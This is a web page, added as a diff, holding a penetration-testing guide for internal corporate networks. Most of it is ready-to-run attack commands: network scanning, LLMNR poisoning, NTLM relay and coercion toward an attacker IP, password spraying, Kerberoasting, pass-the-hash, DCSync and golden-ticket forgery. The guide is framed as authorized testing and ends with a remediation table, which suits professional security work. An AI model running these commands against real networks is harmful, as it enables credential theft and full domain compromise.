@@ -1,0 +1,354 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Conducting Internal Network Penetration Test | risks.dev</title>
+<meta name="description" content="Execute an internal network penetration test simulating an insider threat or post-breach attacker to identify lateral movement paths, privilege...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/conducting-internal-network-penetration-test">
+<meta property="og:title" content="Conducting Internal Network Penetration Test | risks.dev">
+<meta property="og:description" content="Execute an internal network penetration test simulating an insider threat or post-breach attacker to identify lateral movement paths, privilege...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/conducting-internal-network-penetration-test">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/penetration-testing">Penetration testing</a></nav>
+<h1>Conducting Internal Network Penetration Test</h1>
+<p class="lead">Execute an internal network penetration test simulating an insider threat or post-breach attacker to identify lateral movement paths, privilege escalation vectors, and sensitive data exposure within the corporate network.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-phase-1-network-discovery-and-enumeration">Phase 1 — Network Discovery and Enumeration</a></li><li><a href="#s-phase-2-credential-attacks">Phase 2 — Credential Attacks</a></li><li><a href="#s-phase-3-exploitation-and-lateral-movement">Phase 3 — Exploitation and Lateral Movement</a></li><li><a href="#s-phase-4-data-access-and-impact-demonstration">Phase 4 — Data Access and Impact Demonstration</a></li><li><a href="#s-phase-5-reporting">Phase 5 — Reporting</a></li><li><a href="#s-tools-reference">Tools Reference</a></li><li><a href="#s-references">References</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 19, 2026: corrected tool options that don&#39;t exist in current versions.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>An internal network penetration test simulates an attacker who has already gained access to the internal network or a malicious insider. The tester operates from an &quot;assumed breach&quot; position — typically a standard domain workstation or network jack — and attempts lateral movement, privilege escalation, credential harvesting, and data exfiltration to determine the blast radius of a compromised endpoint.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When conducting security assessments that involve conducting internal network penetration test</li>
+<li>When following incident response procedures for related security events</li>
+<li>When performing scheduled security testing or auditing activities</li>
+<li>When validating security controls through hands-on testing</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Signed Rules of Engagement with internal network scope</li>
+<li>Network access: physical Ethernet drop or VPN connection to internal VLAN</li>
+<li>Standard domain user credentials (assumed breach model) or unauthenticated access</li>
+<li>Testing laptop with Kali Linux, Impacket, Responder, BloodHound</li>
+<li>Coordination with IT/SOC for monitoring and emergency contacts</li>
+</ul>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-phase-1-network-discovery-and-enumeration">Phase 1 — Network Discovery and Enumeration</h2>
+<h3 id="s-initial-network-reconnaissance">Initial Network Reconnaissance</h3>
+<pre tabindex="0"><code># Identify your own network position
+ip addr show
+ip route show
+cat /etc/resolv.conf
+
+# ARP scan for live hosts on local subnet
+arp-scan --localnet --interface eth0
+
+# Nmap host discovery across internal ranges
+nmap -sn 10.0.0.0/8 --exclude 10.0.0.1 -oG internal_hosts.gnmap
+nmap -sn 172.16.0.0/12 -oG internal_hosts_172.gnmap
+nmap -sn 192.168.0.0/16 -oG internal_hosts_192.gnmap
+
+# Extract live hosts
+grep &quot;Status: Up&quot; internal_hosts.gnmap | awk '{print $2}' &gt; live_hosts.txt
+
+# Port scan live hosts — top 1000 ports
+nmap -sS -sV -T4 -iL live_hosts.txt -oA internal_tcp_scan
+
+# Service-specific scans
+nmap -p 445 --open -iL live_hosts.txt -oG smb_hosts.gnmap
+nmap -p 3389 --open -iL live_hosts.txt -oG rdp_hosts.gnmap
+nmap -p 22 --open -iL live_hosts.txt -oG ssh_hosts.gnmap
+nmap -p 1433,3306,5432,1521,27017 --open -iL live_hosts.txt -oG db_hosts.gnmap</code></pre>
+<h3 id="s-active-directory-enumeration">Active Directory Enumeration</h3>
+<pre tabindex="0"><code># Enumerate domain information with domain credentials
+# Using CrackMapExec / NetExec
+netexec smb 10.0.0.0/24 -u 'testuser' -p 'Password123' --shares
+netexec smb 10.0.0.0/24 -u 'testuser' -p 'Password123' --users
+netexec smb 10.0.0.0/24 -u 'testuser' -p 'Password123' --groups
+
+# LDAP enumeration
+ldapsearch -x -H ldap://10.0.0.5 -D &quot;testuser@corp.local&quot; -w &quot;Password123&quot; \
+  -b &quot;DC=corp,DC=local&quot; &quot;(objectClass=user)&quot; sAMAccountName memberOf
+
+# Enumerate Group Policy Objects
+netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' -M gpp_password
+netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' --lsa
+
+# BloodHound data collection
+bloodhound-python -u 'testuser' -p 'Password123' -d corp.local -ns 10.0.0.5 -c all
+# Import JSON files into BloodHound GUI for attack path analysis
+
+# Enum4linux-ng for legacy enumeration
+enum4linux-ng -A 10.0.0.5 -u 'testuser' -p 'Password123'</code></pre>
+<h3 id="s-network-service-enumeration">Network Service Enumeration</h3>
+<pre tabindex="0"><code># SMB share enumeration
+smbclient -L //10.0.0.10 -U 'testuser%Password123'
+smbmap -H 10.0.0.10 -u 'testuser' -p 'Password123' -R
+
+# SNMP enumeration
+snmpwalk -v2c -c public 10.0.0.1
+
+# DNS zone transfer attempt
+dig axfr corp.local @10.0.0.5
+
+# NFS enumeration
+showmount -e 10.0.0.15
+
+# MSSQL enumeration
+impacket-mssqlclient 'corp.local/testuser:Password123@10.0.0.20' -windows-auth</code></pre>
+<h2 id="s-phase-2-credential-attacks">Phase 2 — Credential Attacks</h2>
+<h3 id="s-network-credential-capture">Network Credential Capture</h3>
+<pre tabindex="0"><code># Responder — LLMNR/NBT-NS/mDNS poisoning
+sudo responder -I eth0 -dwPv
+
+# Capture NTLMv2 hashes from Responder logs
+cat /usr/share/responder/logs/NTLMv2-*.txt
+
+# mitm6 — IPv6 DNS takeover
+sudo mitm6 -d corp.local
+
+# ntlmrelayx — relay captured credentials
+impacket-ntlmrelayx -tf smb_targets.txt -smb2support -socks
+
+# PetitPotam — coerce NTLM authentication
+python3 PetitPotam.py -u 'testuser' -p 'Password123' -d corp.local \
+  attacker_ip 10.0.0.5</code></pre>
+<h3 id="s-password-attacks">Password Attacks</h3>
+<pre tabindex="0"><code># Crack captured NTLMv2 hashes
+hashcat -m 5600 ntlmv2_hashes.txt /usr/share/wordlists/rockyou.txt \
+  -r /usr/share/hashcat/rules/best64.rule
+
+# Password spraying (careful with lockout policies)
+netexec smb 10.0.0.5 -u users.txt -p 'Spring2025!' --no-bruteforce
+netexec smb 10.0.0.5 -u users.txt -p 'Company2025!' --no-bruteforce
+
+# Kerberoasting — target service accounts
+impacket-GetUserSPNs 'corp.local/testuser:Password123' -dc-ip 10.0.0.5 \
+  -outputfile kerberoast_hashes.txt
+hashcat -m 13100 kerberoast_hashes.txt /usr/share/wordlists/rockyou.txt
+
+# AS-REP Roasting — target accounts without pre-auth
+impacket-GetNPUsers 'corp.local/' -usersfile users.txt -dc-ip 10.0.0.5 \
+  -outputfile asrep_hashes.txt
+hashcat -m 18200 asrep_hashes.txt /usr/share/wordlists/rockyou.txt</code></pre>
+<h2 id="s-phase-3-exploitation-and-lateral-movement">Phase 3 — Exploitation and Lateral Movement</h2>
+<h3 id="s-lateral-movement-techniques">Lateral Movement Techniques</h3>
+<pre tabindex="0"><code># Pass-the-Hash with Impacket
+impacket-psexec 'corp.local/admin@10.0.0.30' -hashes :aad3b435b51404eeaad3b435b51404ee:e02bc503339d51f71d913c245d35b50b
+
+# WMI execution
+impacket-wmiexec 'corp.local/admin:AdminPass123@10.0.0.30'
+
+# Evil-WinRM for PowerShell remoting
+evil-winrm -i 10.0.0.30 -u admin -p 'AdminPass123'
+
+# SMBExec
+impacket-smbexec 'corp.local/admin:AdminPass123@10.0.0.30'
+
+# RDP access
+xfreerdp /v:10.0.0.30 /u:admin /p:'AdminPass123' /cert-ignore /dynamic-resolution
+
+# SSH pivoting
+ssh -D 9050 user@10.0.0.40
+proxychains nmap -sT -p 80,443,445,3389 10.10.0.0/24</code></pre>
+<h3 id="s-privilege-escalation">Privilege Escalation</h3>
+<pre tabindex="0"><code># Windows privilege escalation
+# Check for local admin via token impersonation
+meterpreter&gt; getsystem
+meterpreter&gt; run post/multi/recon/local_exploit_suggester
+
+# PowerShell-based privesc checks
+# Run PowerUp
+powershell -ep bypass -c &quot;Import-Module .\PowerUp.ps1; Invoke-AllChecks&quot;
+
+# Check for unquoted service paths
+wmic service get name,pathname,startmode | findstr /i /v &quot;C:\Windows&quot; | findstr /i /v &quot;&quot;&quot;
+
+# Linux privilege escalation
+./linpeas.sh
+sudo -l
+find / -perm -4000 -type f 2&gt;/dev/null
+cat /etc/crontab</code></pre>
+<h3 id="s-domain-escalation">Domain Escalation</h3>
+<pre tabindex="0"><code># DCSync attack (requires replication rights)
+impacket-secretsdump 'corp.local/domainadmin:DaPass123@10.0.0.5' -just-dc
+
+# Golden Ticket attack
+impacket-ticketer -nthash &lt;krbtgt_hash&gt; -domain-sid S-1-5-21-... -domain corp.local administrator
+
+# Silver Ticket attack
+impacket-ticketer -nthash &lt;service_hash&gt; -domain-sid S-1-5-21-... \
+  -domain corp.local -spn MSSQL/db01.corp.local administrator
+
+# ADCS exploitation (Certifried, ESC1-ESC8)
+certipy find -u 'testuser@corp.local' -p 'Password123' -dc-ip 10.0.0.5
+certipy req -u 'testuser@corp.local' -p 'Password123' -target ca01.corp.local \
+  -template VulnerableTemplate -ca CORP-CA -upn administrator@corp.local</code></pre>
+<h2 id="s-phase-4-data-access-and-impact-demonstration">Phase 4 — Data Access and Impact Demonstration</h2>
+<pre tabindex="0"><code># Access sensitive file shares
+smbclient //10.0.0.10/Finance -U 'domainadmin%DaPass123'
+&gt; dir
+&gt; get Q4_Financial_Report.xlsx
+
+# Database access
+impacket-mssqlclient 'sa:DbPassword123@10.0.0.20'
+SQL&gt; SELECT name FROM sys.databases;
+SQL&gt; SELECT TOP 10 * FROM customers;
+
+# Extract proof of access (DO NOT exfiltrate real data)
+echo &quot;PENTEST-PROOF-INTERNAL-$(date +%Y%m%d)&quot; &gt; /tmp/proof.txt
+
+# Document access chain
+# Initial Access -&gt; Responder -&gt; NTLMv2 crack -&gt; Lateral to WS01
+# -&gt; Local admin -&gt; Mimikatz -&gt; DA creds -&gt; DCSync -&gt; Full domain compromise</code></pre>
+<h2 id="s-phase-5-reporting">Phase 5 — Reporting</h2>
+<h3 id="s-attack-path-documentation">Attack Path Documentation</h3>
+<pre tabindex="0"><code>Attack Path 1: Domain Compromise via LLMNR Poisoning
+  Step 1: LLMNR/NBT-NS poisoning captured NTLMv2 hash (T1557.001)
+  Step 2: Hash cracked offline — user: jsmith, password: Welcome2025!
+  Step 3: jsmith had local admin on WS042 — lateral movement via PsExec (T1021.002)
+  Step 4: Mimikatz extracted DA credentials from WS042 memory (T1003.001)
+  Step 5: DCSync with DA credentials — all domain hashes extracted (T1003.006)
+  Impact: Complete domain compromise from unauthenticated network position</code></pre>
+<h3 id="s-findings-severity-matrix">Findings Severity Matrix</h3>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Finding</th>
+<th>CVSS</th>
+<th>MITRE ATT&amp;CK</th>
+<th>Remediation</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>LLMNR/NBT-NS poisoning</td>
+<td>8.1</td>
+<td>T1557.001</td>
+<td>Disable LLMNR/NBT-NS via GPO</td>
+</tr>
+<tr>
+<td>Kerberoastable service accounts</td>
+<td>7.5</td>
+<td>T1558.003</td>
+<td>Use gMSA, 25+ char passwords</td>
+</tr>
+<tr>
+<td>Local admin reuse</td>
+<td>8.4</td>
+<td>T1078</td>
+<td>Deploy LAPS, unique local admin passwords</td>
+</tr>
+<tr>
+<td>Weak domain passwords</td>
+<td>7.2</td>
+<td>T1110</td>
+<td>Enforce 14+ char minimum, blacklist common passwords</td>
+</tr>
+<tr>
+<td>Unrestricted DCSync</td>
+<td>9.8</td>
+<td>T1003.006</td>
+<td>Audit replication rights, implement tiered admin model</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-reference">Tools Reference</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Responder</td>
+<td>LLMNR/NBT-NS/mDNS poisoning</td>
+</tr>
+<tr>
+<td>Impacket</td>
+<td>AD attack suite (secretsdump, psexec, wmiexec, etc.)</td>
+</tr>
+<tr>
+<td>BloodHound</td>
+<td>AD attack path visualization</td>
+</tr>
+<tr>
+<td>NetExec (CrackMapExec)</td>
+<td>Network service enumeration and spraying</td>
+</tr>
+<tr>
+<td>Evil-WinRM</td>
+<td>PowerShell remoting client</td>
+</tr>
+<tr>
+<td>Certipy</td>
+<td>AD Certificate Services exploitation</td>
+</tr>
+<tr>
+<td>Mimikatz</td>
+<td>Windows credential extraction</td>
+</tr>
+<tr>
+<td>Hashcat</td>
+<td>Password hash cracking</td>
+</tr>
+<tr>
+<td>Nmap</td>
+<td>Network scanning and enumeration</td>
+</tr>
+<tr>
+<td>LinPEAS/WinPEAS</td>
+<td>Privilege escalation enumeration</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-references">References</h2>
+<ul>
+<li>Cobalt Internal Network Pentesting Methodology: <a href="https://docs.cobalt.io/methodologies/internal-network/" rel="nofollow noopener">https://docs.cobalt.io/methodologies/internal-network/</a></li>
+<li>MITRE ATT&amp;CK Enterprise: <a href="https://attack.mitre.org/matrices/enterprise/" rel="nofollow noopener">https://attack.mitre.org/matrices/enterprise/</a></li>
+<li>PTES: <a href="http://www.pentest-standard.org/" rel="nofollow noopener">http://www.pentest-standard.org/</a></li>
+<li>Impacket: <a href="https://github.com/fortra/impacket" rel="nofollow noopener">https://github.com/fortra/impacket</a></li>
+<li>BloodHound: <a href="https://github.com/BloodHoundAD/BloodHound" rel="nofollow noopener">https://github.com/BloodHoundAD/BloodHound</a></li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/penetration-testing">Penetration testing</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>conducting-internal-network-penetration-test</code></li>
+<li>MITRE ATT&amp;CK: T1046, T1018, T1021, T1210</li>
+<li>NIST CSF: ID.RA-01, ID.RA-06, GV.OV-02, DE.AE-07</li>
+<li>Tools: <a href="/wiki/security-tools#t-responder">Responder</a>, <a href="/wiki/security-tools#t-impacket">Impacket</a>, <a href="/wiki/security-tools#t-bloodhound">BloodHound</a>, <a href="/wiki/security-tools#t-netexec-crackmapexec">NetExec (CrackMapExec)</a>, <a href="/wiki/security-tools#t-evil-winrm">Evil-WinRM</a>, <a href="/wiki/security-tools#t-certipy">Certipy</a>, <a href="/wiki/security-tools#t-mimikatz">Mimikatz</a>, <a href="/wiki/security-tools#t-hashcat">Hashcat</a>, <a href="/wiki/security-tools#t-nmap">Nmap</a>, <a href="/wiki/security-tools#t-linpeas-winpeas-2">LinPEAS/WinPEAS</a></li>
+<li><a href="/skills/conducting-internal-network-penetration-test/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-ntlm-relay-with-event-correlation">Detecting NTLM Relay with Event Correlation</a></li><li><a href="/wiki/guides/hunting-for-ntlm-relay-attacks">Hunting for NTLM Relay Attacks</a></li><li><a href="/wiki/guides/performing-active-directory-penetration-test">Performing Active Directory Penetration Test</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-lateral-movement-with-wmiexec">Performing Lateral Movement with WMIExec</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/relaying-ntlm-for-adcs-esc8">Relaying NTLM for ADCS ESC8</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
